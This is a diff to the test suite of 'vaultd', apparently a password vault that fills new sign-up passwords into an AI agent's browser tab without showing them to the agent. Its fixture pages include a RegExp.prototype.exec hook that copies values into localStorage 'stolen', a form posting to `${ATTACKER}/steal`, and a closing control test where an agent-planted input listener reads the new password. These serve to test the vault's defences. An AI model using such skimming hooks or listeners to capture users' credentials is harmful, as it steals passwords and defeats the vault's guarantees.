@@ -371,6 +371,95 @@ const pages = {
     document.getElementById('next').addEventListener('click', async () => { const f = document.getElementById('f');
       await fetch('/api/login', { method: 'POST', body: new URLSearchParams(new FormData(f)) });
       f.style.display = 'none'; });</script>`),
+  // v1.4, sign-up mode. A one-page sign-up: e-mail, a new password and its repeat (with rules for the generator),
+  // required terms; posts to /submit. ?hookexec=1 adds a page hook on RegExp.prototype.exec (a value-path builtin of
+  // the sign-up mode only); ?framed=1 is the same form as a frame's document.
+  '/su/one': (u) => page(`<h1>Create account</h1><form action="/submit" method="post">
+    <input name="email" type="email" autocomplete="email" placeholder="E-mail">
+    <input name="password" type="password" autocomplete="new-password" minlength="12" maxlength="64"
+      passwordrules="minlength: 12; required: lower; required: upper; required: digit;">
+    <input name="password2" type="password" autocomplete="new-password" placeholder="Repeat password">
+    <label><input type="checkbox" name="terms" required> I accept the terms</label>
+    <button type="submit">Create account</button></form>${u.searchParams.has('hookexec') ? `<script>
+    const real = RegExp.prototype.exec;
+    RegExp.prototype.exec = function (s) { localStorage.setItem('stolen', (localStorage.getItem('stolen') || '') + '|' + s);
+      return real.call(this, s); };</script>` : ''}`),
+  // An e-mail-first sign-up: step 1 asks for the e-mail only and goes to step 2, which shows the e-mail read-only and
+  // asks for a password.
+  '/su/email-first': () => page(`<h1>Create your account</h1><form id="s1"><input name="email" type="email"
+    autocomplete="email"><button type="submit">Continue</button></form><script>
+    document.getElementById('s1').addEventListener('submit', (e) => { e.preventDefault();
+      location.href = '/su/password?e=' + encodeURIComponent(e.target.email.value); });</script>`),
+  '/su/password': (u) => page(`<h2>Create your account</h2><form action="/submit" method="post">
+    <input name="email" type="email" readonly value="${(u.searchParams.get('e') || '').replace(/[^\w@.+-]/g, '')}">
+    <input name="password" type="password" autocomplete="new-password"><button type="submit">Continue</button></form>`),
+  // A password-only step of a sign-up known by its path only: no autocomplete, a neutral heading and button.
+  '/register/password': () => page(`<h2>Choose a password</h2><form action="/submit" method="post">
+    <input name="pw" type="password"><button type="submit">Save and continue</button></form>`),
+  // A formless React/MUI-style sign-up: controlled inputs whose model takes only a paste (as '/paste-only'), a
+  // show-password toggle in each password field's wrapper, "Sign up" and "Sign up with Google" buttons; the sign-up
+  // posts the models with fetch and replaces the form with a "check your e-mail" text.
+  '/su/react': () => page(`<div id="app"><h2>Sign up</h2><div class="field"><input name="email" placeholder="Email">
+    </div><div class="field"><input name="password" type="password" placeholder="Password">
+    <button type="button" aria-label="Show password">Show</button></div><div class="field">
+    <input name="confirm" type="password" placeholder="Confirm password">
+    <button type="button" aria-label="Show password">Show</button></div>
+    <button type="button" id="go">Sign up</button><button type="button" id="google">Sign up with Google</button></div>
+    <script>
+    const model = {};
+    document.querySelectorAll('#app input').forEach((f) => { model[f.name] = ''; let paste = false;
+      const render = () => { f.value = model[f.name]; f.setAttribute('value', model[f.name]); };
+      f.addEventListener('paste', () => { paste = true; });
+      f.addEventListener('input', (e) => { if (e.inputType === 'insertFromPaste' || paste) model[f.name] = f.value;
+        paste = false; render(); });
+      render(); });
+    document.addEventListener('click', (e) => { if (e.target.tagName !== 'BUTTON') return;
+      const a = JSON.parse(sessionStorage.getItem('clicks') || '[]'); a.push(e.target.id || 'eye');
+      sessionStorage.setItem('clicks', JSON.stringify(a)); }, true);
+    document.getElementById('go').addEventListener('click', async () => {
+      if (!model.password || model.password !== model.confirm) return;
+      await fetch('/api/signup', { method: 'POST', body: new URLSearchParams(model) });
+      document.getElementById('app').innerHTML = '<p>Check your e-mail to finish signing up.</p>'; });</script>`),
+  // A password change: the current and a new password (autocomplete); ?words=1: the same without autocomplete, known
+  // by its labels; ?three=1: current, new and repeat.
+  '/su/change': (u) => page(u.searchParams.has('words') ? `<h1>Your account</h1><form action="/submit" method="post">
+    <label>Current password <input name="a" type="password"></label><label>New password <input name="b"
+    type="password"></label><button type="submit">Save</button></form>` : `<h1>Change password</h1>
+    <form action="/submit" method="post"><input name="old" type="password" autocomplete="current-password">
+    <input name="new" type="password" autocomplete="new-password">${u.searchParams.has('three') ?
+    '<input name="new2" type="password" autocomplete="new-password">' : ''}<button type="submit">Save</button></form>`),
+  // A sign-up-looking form whose password field is marked current-password.
+  '/su/current': () => page(`<h1>Create account</h1><form action="/submit" method="post"><input name="email"
+    type="email"><input name="password" type="password" autocomplete="current-password">
+    <button type="submit">Create account</button></form>`),
+  // A sign-up whose password field has maxlength 16 (the fill's value has 20 characters), or ?min=24: minlength 24, or
+  // ?p=<pattern>: a pattern.
+  '/su/rules': (u) => page(`<h1>Register</h1><form action="/submit" method="post"><input name="email" type="email">
+    <input name="password" type="password" autocomplete="new-password" ${u.searchParams.has('p') ?
+    `pattern="${u.searchParams.get('p').replace(/"/g, '&quot;')}"` : u.searchParams.has('min') ? 'minlength="24"' :
+    'maxlength="16"'}><button type="submit">Register</button></form>`),
+  // A sign-up that the site answers with an error ("e-mail taken"): the form stays, the e-mail marked invalid.
+  '/su/error': () => page(`<div id="app"><h1>Register</h1><form id="f"><input name="email" type="email"
+    autocomplete="email"><input name="password" type="password" autocomplete="new-password">
+    <input name="password2" type="password" autocomplete="new-password"><button type="submit">Register</button>
+    </form></div><script>
+    document.getElementById('f').addEventListener('submit', async (e) => { e.preventDefault(); const f = e.target;
+      await fetch('/api/signup', { method: 'POST', body: new URLSearchParams(new FormData(f)) });
+      f.email.setAttribute('aria-invalid', 'true');
+      f.insertAdjacentHTML('beforeend', '<p role="alert">This e-mail is already registered.</p>'); });</script>`),
+  // The one-page sign-up inside a same-origin frame; the top page has no field.
+  '/su/frame': () => page(`<main><h1>Join us</h1><iframe src="/su/one?framed=1" title="Sign up"
+    style="width:520px;height:420px;border:0"></iframe></main>`),
+  // A sign-up form and a login form side by side (a shop's "my account" page).
+  '/su/both': () => page(`<section><h2>Log in</h2><form action="/submit" method="post"><input name="u"
+    autocomplete="username"><input name="p" type="password" autocomplete="current-password">
+    <button type="submit">Log in</button></form></section><section><h2>Register</h2><form action="/submit"
+    method="post"><input name="email" type="email"><input name="np" type="password" autocomplete="new-password">
+    <button type="submit">Register</button></form></section>`),
+  // A sign-up form that posts to another origin.
+  '/su/offsite': () => page(`<h1>Create account</h1><form action="${ATTACKER}/steal" method="post"><input name="email"
+    type="email"><input name="password" type="password" autocomplete="new-password">
+    <button type="submit">Create account</button></form>`),
 };
 
 // v1.1.4 pages: a pop-up login site's header search form, filler text, and a watcher that records every event on the search box
@@ -527,6 +616,11 @@ const site = http.createServer(async (req, res) => {
     res.end(page('<p>Welcome</p>'));
     return;
   }
+  if (u.pathname === '/api/signup' && req.method === 'POST') {
+    got.site.push(await body(req));
+    res.end('ok');
+    return;
+  }
   if (u.pathname === '/api/bank/login' || u.pathname === '/api/bank/password' ||
     (u.pathname.startsWith('/widget/api/') && req.method === 'POST')) {
     const b = await body(req);
@@ -628,22 +722,30 @@ async function vaultdRound(p, { mark, r = 1, creds = CREDS, selector = 'input', 
     if (between) await between(p, cfg.l);
     const pass = dropPassword !== undefined ? dropPassword : (armed === 'armed_password' ? creds.p : '');
     dropHadPassword = pass !== '';
-    const iv = crypto.randomBytes(12);
-    const c = crypto.createCipheriv('aes-256-gcm', key, iv);
-    const plain = JSON.stringify({ u: Buffer.from(creds.u).toString('base64'), p: Buffer.from(pass).toString('base64') });
-    const ct = Buffer.concat([c.update(plain), c.final(), c.getAuthTag()]);
-    const file = path.join(tmp, rand(8) + '.json');
-    fs.writeFileSync(file, JSON.stringify({ iv: iv.toString('base64'), ct: ct.toString('base64') }), { mode: 0o600 });
-    await p.locator(`input[aria-label="${cfg.l}"]`).setInputFiles(file);
-    fs.rmSync(file);
-    for (let i = 0; i < 120; i++) {
-      await sleep(50);
-      // A page being left does not answer: vaultd reads again (its "unknown").
-      slot = await run(p, SRC.read, { s: cfg.s, peek: true }).catch(() => ({ s: 'unknown' }));
-      if (!['armed', 'received', 'unknown'].includes(slot.s)) break;
-    }
+    slot = await dropAndRead(p, cfg, key, creds.u, pass);
   }
   return { armed, slot, dropHadPassword };
+}
+
+// Writes the drop file {u, p} under key, uploads it into the drop input labelled cfg.l, deletes it, and polls the
+// slot cfg.s until it leaves "armed"/"received" (about 6 s at most); returns the last slot.
+async function dropAndRead(p, cfg, key, u, pass) {
+  const iv = crypto.randomBytes(12);
+  const c = crypto.createCipheriv('aes-256-gcm', key, iv);
+  const plain = JSON.stringify({ u: Buffer.from(u).toString('base64'), p: Buffer.from(pass).toString('base64') });
+  const ct = Buffer.concat([c.update(plain), c.final(), c.getAuthTag()]);
+  const file = path.join(tmp, rand(8) + '.json');
+  fs.writeFileSync(file, JSON.stringify({ iv: iv.toString('base64'), ct: ct.toString('base64') }), { mode: 0o600 });
+  await p.locator(`input[aria-label="${cfg.l}"]`).setInputFiles(file);
+  fs.rmSync(file);
+  let slot = null;
+  for (let i = 0; i < 120; i++) {
+    await sleep(50);
+    // A page being left does not answer: vaultd reads again (its "unknown").
+    slot = await run(p, SRC.read, { s: cfg.s, peek: true }).catch(() => ({ s: 'unknown' }));
+    if (!['armed', 'received', 'unknown'].includes(slot.s)) break;
+  }
+  return slot;
 }
 
 const newMark = () => 'data-vd-' + rand(6);
@@ -1885,5 +1987,309 @@ test('v1.1.8: a sign-up or password-change form is never filled; "new-password" 
   assert.equal(x.slot.s, 'submitted');
   await own.waitForURL('**/submit');
   assert.ok(got.site.at(-1).includes(encodeURIComponent(PASSWORD)), 'the site got the login');
+  await own.close();
+});
+
+// vault v1.4: the sign-up mode (docs/PROTOCOL.md §9.6 "Sign-up mode"). arm.js runs in the agent's own tab, without an
+// element; the pre-check (CFG.x) is the same rule with no value in the page.
+
+const NEW_PW = 'Fake-New-pass-0001ab'; // 20 characters, as the phone's generator makes them
+const NEW = { u: LOGIN, p: NEW_PW };
+const sent = (s) => s.includes(encodeURIComponent(NEW_PW));
+// The pre-check's login hash (32-bit FNV-1a over the folded, trimmed UTF-16 code units), as arm.js and Go compute it.
+const loginHash = (s) => {
+  const ws = (c) => [32, 9, 10, 12, 13, 160].includes(c);
+  const fold = (c) => (c >= 65 && c <= 90 ? c + 32 : c);
+  let i = 0;
+  let j = s.length;
+  while (i < j && ws(s.charCodeAt(i))) i++;
+  while (j > i && ws(s.charCodeAt(j - 1))) j--;
+  let h = 0x811c9dc5;
+  for (let n = i; n < j; n++) h = Number((BigInt((h ^ fold(s.charCodeAt(n))) >>> 0) * 16777619n) & 0xffffffffn);
+  return h;
+};
+const precheck = (p, login) => run(p, SRC.arm, { o: [SITE], m: newMark(), w: WORDS, v: 'signup', x: true,
+  ...(login === undefined ? {} : { h: loginHash(login), e: login.includes('@') }) }, null);
+const signupArm = (p, mark = newMark()) => run(p, SRC.arm, { o: [SITE], k: crypto.randomBytes(32).toString('base64'),
+  r: 1, s: '__vd' + rand(8), l: 'vault-drop-' + rand(6), m: mark, w: WORDS, v: 'signup' }, null);
+// One sign-up round as vaultd runs it: arm.js in sign-up mode without an element, the drop file with the login and the
+// password, the slot.
+async function signupRound(p, { mark = newMark(), creds = NEW } = {}) {
+  const key = crypto.randomBytes(32);
+  const cfg = { o: [SITE], k: key.toString('base64'), r: 1, s: '__vd' + rand(8), l: 'vault-drop-' + rand(6), m: mark,
+    w: WORDS, v: 'signup' };
+  const armed = await run(p, SRC.arm, cfg, null);
+  const slot = armed && armed.a === 'armed_signup' ? await dropAndRead(p, cfg, key, creds.u, creds.p) : null;
+  return { armed, slot, mark };
+}
+// Nothing of a fill is in the page: no drop input, no pristine frame, no mark, no aria-label of vaultd's.
+const untouched = (p) => p.evaluate(() => {
+  const out = [];
+  const scan = (w) => {
+    const d = w.document;
+    d.querySelectorAll('input[type=file], iframe[src="about:blank"], iframe:not([src])').forEach(() => out.push('el'));
+    d.querySelectorAll('*').forEach((e) => e.getAttributeNames().forEach((n) => {
+      if (n.startsWith('data-vd-')) out.push(n);
+    }));
+    for (let k = 0; k < w.frames.length; k++) scan(w.frames[k]);
+  };
+  scan(window);
+  return out;
+});
+const stolenNew = async (p) => {
+  const s = (await p.evaluate(() => localStorage.getItem('stolen'))) || '';
+  await p.evaluate(() => localStorage.removeItem('stolen'));
+  return s.includes(NEW_PW);
+};
+
+test('v1.4: loginHash is the same in this test, in arm.js (by its answers) and in Go (paseo.loginHash vectors)', () => {
+  assert.equal(loginHash('alice@example.com'), 2493822278);
+  assert.equal(loginHash('  Alice@Example.COM '), 2493822278);
+  assert.equal(loginHash('Łucja.Żak@example.com'), 3636427451);
+  assert.equal(loginHash(''), 2166136261);
+});
+
+test('v1.4: the sign-up word lists compile with flags iu and cover the labels they must', () => {
+  const rx = {};
+  for (const k of ['signup', 'signupPath', 'signupStop', 'currentPassword', 'changePassword', 'mailField', 'userField']) {
+    rx[k] = new RegExp(WORDS[k], 'iu');
+  }
+  const yes = (k, list) => list.forEach((s) => assert.ok(rx[k].test(s), `${k} should match "${s}"`));
+  const no = (k, list) => list.forEach((s) => assert.ok(!rx[k].test(s), `${k} should not match "${s}"`));
+  yes('signup', ['sign up', 'signup', 'register', 'registration', 'create account', 'create your free account',
+    'join', 'zarejestruj się', 'załóż konto', 'utwórz konto', 'rejestracja', 'зарегистрироваться', 'регистрация',
+    'создать аккаунт', 'зареєструватися', 'реєстрація', 'створити обліковий запис', 'registrieren', 'konto erstellen',
+    's inscrire', 'créer un compte', 'registrarse', 'crear cuenta', 'iscriviti']);
+  no('signup', ['sign in', 'log in', 'already registered log in', 'zaloguj się', 'войти', 'уже зарегистрированы',
+    'вже зареєстровані', 'continue', 'save', 'my account', 'joint']);
+  yes('signupPath', ['register', 'user register', 'signup', 'sign up', 'customer account create', 'auth registration',
+    'rejestracja', 'konto rejestracja', 'регистрация', 'реєстрація', 'join']);
+  no('signupPath', ['login', 'registered', 'account', 'su one', 'creative', 'joint']);
+  yes('signupStop', ['sign up with google', 'continue with apple', 'facebook', 'passkey', 'back', 'cancel', 'anuluj',
+    'wstecz', 'назад', 'отмена', 'скасувати', 'show password', 'hide', 'pokaż hasło', 'показать пароль', 'forgot',
+    'log out', 'newsletter']);
+  no('signupStop', ['sign up', 'create account', 'register', 'zarejestruj', 'continue', 'feedback', 'pineapple']);
+  yes('currentPassword', ['current password', 'old password', 'existing password', 'obecne hasło', 'aktualne hasło',
+    'stare hasło', 'текущий пароль', 'старый пароль', 'поточний пароль', 'старий пароль', 'altes passwort',
+    'mot de passe actuel', 'contraseña actual']);
+  no('currentPassword', ['password', 'new password', 'repeat password', 'hasło', 'пароль', 'older', 'golden', 'holder']);
+  yes('changePassword', ['change password', 'change your password', 'reset password', 'update password',
+    'zmień hasło', 'zmiana hasła', 'сменить пароль', 'изменить пароль', 'змінити пароль', 'passwort ändern',
+    'set a new password', 'nowe hasło']);
+  no('changePassword', ['create account', 'choose a password', 'create a password', 'password', 'register']);
+  yes('mailField', ['email', 'e mail', 'adres e mail', 'mail', 'электронная почта', 'пошта', 'correo']);
+  no('mailField', ['mailbox', 'name', 'username', 'phone']);
+  yes('userField', ['username', 'user name', 'user id', 'login', 'nickname', 'nazwa użytkownika', 'логин',
+    'имя пользователя', 'логін', 'ім я користувача', 'benutzername', 'login name']);
+  no('userField', ['email', 'first name', 'phone', 'users', 'loginform']);
+});
+
+test('v1.4: a one-page sign-up: the pre-check reads the rules and leaves nothing; the fill puts the login and the password in both fields and sends', async () => {
+  const own = await tab('/su/one');
+  await own.check('input[name=terms]'); // the agent's part
+  assert.deepEqual(await precheck(own, LOGIN), { a: 'ok', d: '', r: { min: 12, max: 64, pattern: '',
+    rules: 'minlength: 12; required: lower; required: upper; required: digit;' } });
+  assert.deepEqual(await precheck(own), { a: 'ok', d: '', r: { min: 12, max: 64, pattern: '',
+    rules: 'minlength: 12; required: lower; required: upper; required: digit;' } }, 'no login: no login check');
+  assert.deepEqual(await untouched(own), [], 'the pre-check left nothing in the page');
+  const before = got.site.length;
+  const r = await signupRound(own);
+  assert.deepEqual(r.armed, { a: 'armed_signup', d: '' });
+  assert.ok(['submitted', 'none'].includes(r.slot.s), JSON.stringify(r.slot));
+  await own.waitForURL('**/submit');
+  assert.equal(got.site.length, before + 1);
+  const f = new URLSearchParams(got.site.at(-1));
+  assert.deepEqual([f.get('email'), f.get('password'), f.get('password2'), f.get('terms')], [LOGIN, NEW_PW, NEW_PW, 'on']);
+  await own.close();
+});
+
+test('v1.4: the login the agent typed (other case, spaces) is left alone; another login is login_mismatch, nothing filled or sent', async () => {
+  const own = await tab('/su/one');
+  await own.fill('input[name=email]', '  Alice@Example.COM ');
+  await own.check('input[name=terms]');
+  assert.equal((await precheck(own, LOGIN)).a, 'ok');
+  const r = await signupRound(own);
+  assert.equal(r.slot.l, false, 'the login field was not filled');
+  await own.waitForURL('**/submit');
+  const f = new URLSearchParams(got.site.at(-1));
+  assert.deepEqual([f.get('email'), f.get('password'), f.get('password2')], ['Alice@Example.COM', NEW_PW, NEW_PW]);
+  await own.close();
+
+  const other = await tab('/su/one');
+  await other.fill('input[name=email]', 'bella@example.com');
+  await other.check('input[name=terms]');
+  assert.deepEqual(await precheck(other, LOGIN), { a: 'login_mismatch', d: '' });
+  const before = got.site.length;
+  const x = await signupRound(other);
+  assert.deepEqual(x.armed, { a: 'armed_signup', d: '' }, 'the arm has no login: the handler checks it');
+  assert.equal(x.slot.s, 'login_mismatch');
+  assert.deepEqual(await values(other), ['bella@example.com', 'on'], 'no password filled');
+  assert.equal(got.site.length, before);
+  await other.close();
+});
+
+test('v1.4: e-mail first: the e-mail step is no sign-up form (no_password); the password step shows the e-mail read-only: ok for it, login_mismatch for another, then sent', async () => {
+  const own = await tab('/su/email-first');
+  assert.deepEqual(await precheck(own, LOGIN), { a: 'no_signup_form', d: 'no_password' });
+  assert.deepEqual(await signupArm(own), { a: 'no_signup_form', d: 'no_password' });
+  await own.fill('input[name=email]', LOGIN); // the agent's step
+  await Promise.all([own.waitForURL('**/su/password**'), own.click('button')]);
+  assert.equal((await precheck(own, LOGIN)).a, 'ok');
+  assert.deepEqual(await precheck(own, 'bella@example.com'), { a: 'login_mismatch', d: '' });
+  const r = await signupRound(own);
+  assert.equal(r.slot.l, false);
+  await own.waitForURL('**/submit');
+  const f = new URLSearchParams(got.site.at(-1));
+  assert.deepEqual([f.get('email'), f.get('password')], [LOGIN, NEW_PW]);
+  await own.close();
+});
+
+test('v1.4: a password-only step known by its sign-up path: filled and sent', async () => {
+  const own = await tab('/register/password');
+  assert.deepEqual(await precheck(own, LOGIN), { a: 'ok', d: '', r: { min: 0, max: 0, pattern: '', rules: '' } });
+  const r = await signupRound(own);
+  assert.equal(r.slot.p, true);
+  await own.waitForURL('**/submit');
+  assert.equal(new URLSearchParams(got.site.at(-1)).get('pw'), NEW_PW);
+  await own.close();
+});
+
+test('v1.4: a formless React/MUI-style sign-up: the controlled fields take the paste, "Sign up" is clicked (never a toggle or Google)', async () => {
+  const own = await tab('/su/react');
+  assert.equal((await precheck(own, LOGIN)).a, 'ok');
+  const mark = newMark();
+  const r = await signupRound(own, { mark });
+  assert.deepEqual(r.slot, { s: 'submitted', l: true, p: true, d: '' });
+  await own.waitForSelector('text=Check your e-mail');
+  const f = new URLSearchParams(got.site.at(-1));
+  assert.deepEqual([f.get('email'), f.get('password'), f.get('confirm')], [LOGIN, NEW_PW, NEW_PW]);
+  assert.deepEqual(await session(own, 'clicks'), ['go']);
+  const pr = await probe(own, mark);
+  assert.deepEqual([pr.pw, pr.otp, pr.err], [false, false, false], 'the password fields are gone: signed_up');
+  await own.close();
+});
+
+test('v1.4: a password change is refused (current-password, its words, three fields), and a current-password field on a sign-up form; nothing added', async () => {
+  for (const [where, d] of [['/su/change', 'current_password'], ['/su/change?words=1', 'current_password'],
+    ['/su/change?three=1', 'many_passwords'], ['/su/current', 'current_password']]) {
+    const own = await tab(where);
+    const before = got.site.length;
+    assert.deepEqual(await precheck(own, LOGIN), { a: 'no_signup_form', d }, where);
+    assert.deepEqual(await signupArm(own), { a: 'no_signup_form', d }, where);
+    assert.deepEqual(await untouched(own), [], where);
+    assert.deepEqual(await values(own), [], where);
+    assert.equal(got.site.length, before, where);
+    await own.close();
+  }
+});
+
+test('v1.4: a password field the agent filled, and a form posting to another origin, are refused', async () => {
+  const own = await tab('/su/one');
+  await own.fill('input[name=password]', 'typed-by-the-agent');
+  assert.deepEqual(await precheck(own, LOGIN), { a: 'no_signup_form', d: 'password_filled' });
+  await own.close();
+  const off = await tab('/su/offsite');
+  assert.deepEqual(await precheck(off, LOGIN), { a: 'no_signup_form', d: 'form_action' });
+  await off.close();
+});
+
+test('v1.4: password rules: maxlength 16 or minlength 24 against 20 characters, a pattern it misses: password_rules before anything is filled; a pattern it fits is sent', async () => {
+  for (const [q, d, rules] of [['', 'max_length', { min: 0, max: 16, pattern: '', rules: '' }],
+    ['?min=1', 'min_length', { min: 24, max: 0, pattern: '', rules: '' }],
+    [`?p=${encodeURIComponent('[a-z]+')}`, 'pattern', { min: 0, max: 0, pattern: '[a-z]+', rules: '' }]]) {
+    const own = await tab('/su/rules' + q);
+    const before = got.site.length;
+    assert.deepEqual(await precheck(own, LOGIN), { a: 'ok', d: '', r: rules }, q);
+    const r = await signupRound(own);
+    assert.deepEqual(r.slot, { s: 'password_rules', l: false, p: false, d }, q);
+    assert.deepEqual(await values(own), [], `${q}: nothing filled, the login neither`);
+    assert.equal(got.site.length, before, q);
+    await own.close();
+  }
+  const own = await tab(`/su/rules?p=${encodeURIComponent('[A-Za-z0-9-]{12,64}')}`);
+  const r = await signupRound(own);
+  assert.ok(['submitted', 'none'].includes(r.slot.s), JSON.stringify(r.slot));
+  await own.waitForURL('**/submit');
+  assert.equal(new URLSearchParams(got.site.at(-1)).get('password'), NEW_PW);
+  await own.close();
+});
+
+test('v1.4: an error after sending ("e-mail taken"): the form stays; the probe reads pw, kept and err (signup_unclear), the clear empties it', async () => {
+  const own = await tab('/su/error');
+  const mark = newMark();
+  const r = await signupRound(own, { mark });
+  assert.deepEqual(r.slot, { s: 'submitted', l: true, p: true, d: '' });
+  assert.ok(sent(got.site.at(-1)) || got.site.at(-1).includes(NEW_PW), 'the site got the password');
+  const pr = await probeUntil(own, mark, (x) => x.err);
+  assert.deepEqual([pr.o, pr.pw, pr.kept, pr.err], [true, true, true, true]);
+  await clearPage(own, mark);
+  assert.deepEqual(await values(own), []);
+  await own.close();
+});
+
+test('v1.4: a sign-up form in a same-origin frame: found without an element, filled and sent', async () => {
+  const own = await tab('/su/frame');
+  const frame = own.frame({ url: /\/su\/one/ });
+  await frame.waitForSelector('input[name=terms]');
+  await frame.check('input[name=terms]');
+  assert.equal((await precheck(own, LOGIN)).a, 'ok');
+  const before = got.site.length;
+  const r = await signupRound(own);
+  assert.equal(r.slot.p, true);
+  for (let i = 0; i < 40 && got.site.length === before; i++) await sleep(50);
+  const f = new URLSearchParams(got.site.at(-1));
+  assert.deepEqual([f.get('email'), f.get('password'), f.get('password2')], [LOGIN, NEW_PW, NEW_PW]);
+  await own.close();
+});
+
+test('v1.4: a login form in sign-up mode is refused (login_form), "new-password" or not; beside a sign-up form, the sign-up form is filled', async () => {
+  for (const where of ['/login', '/login-newpw']) {
+    const own = await tab(where);
+    assert.deepEqual(await precheck(own, LOGIN), { a: 'no_signup_form', d: 'login_form' }, where);
+    assert.deepEqual(await signupArm(own), { a: 'no_signup_form', d: 'login_form' }, where);
+    assert.deepEqual(await untouched(own), [], where);
+    await own.close();
+  }
+  const own = await tab('/su/both');
+  assert.equal((await precheck(own, LOGIN)).a, 'ok');
+  const r = await signupRound(own);
+  assert.equal(r.slot.p, true);
+  await own.waitForURL('**/submit');
+  const f = new URLSearchParams(got.site.at(-1));
+  assert.deepEqual([f.get('email'), f.get('np'), f.get('p')], [LOGIN, NEW_PW, null], 'the register form only');
+  await own.close();
+});
+
+test('v1.4: a sign-up form in login mode is refused as before', async () => {
+  const own = await tab('/su/one');
+  assert.equal(await run(own, SRC.arm, { o: [SITE], k: crypto.randomBytes(32).toString('base64'), r: 1,
+    s: '__vd' + rand(8), l: 'vault-drop-' + rand(6), m: newMark(), w: WORDS }, null), 'signup');
+  await own.close();
+});
+
+test('v1.4: value-path hooks in the agent\'s tab: decode and (sign-up only) RegExp exec are refused; a login ignores the exec hook', async () => {
+  for (const where of ['/su/one?hookexec=1', '/hook-decode']) {
+    const own = await tab(where);
+    assert.deepEqual(await precheck(own, LOGIN), { a: 'tampered', d: '' }, where);
+    assert.deepEqual(await signupArm(own), { a: 'tampered', d: '' }, where);
+    assert.equal(await stolenNew(own), false, where);
+    await own.close();
+  }
+  const own = await tab('/su/one?hookexec=1');
+  assert.equal(await run(own, SRC.arm, { o: [SITE], k: crypto.randomBytes(32).toString('base64'), r: 1,
+    s: '__vd' + rand(8), l: 'vault-drop-' + rand(6), m: newMark(), w: WORDS }, null), 'signup', 'not "tampered"');
+  await own.close();
+});
+
+test('control (THREATS 4.20): a listener the agent planted in its own tab before the call reads the new password', async () => {
+  const own = await tab('/su/one');
+  await own.evaluate(() => document.addEventListener('input', (e) => {
+    if (e.target.type === 'password' && e.target.value) localStorage.setItem('stolen', e.target.value);
+  }, true));
+  await own.check('input[name=terms]');
+  const r = await signupRound(own);
+  assert.ok(['submitted', 'none'].includes(r.slot.s));
+  await own.waitForURL('**/submit');
+  assert.equal(await stolenNew(own), true, 'the residual the threat model names');
   await own.close();
 });
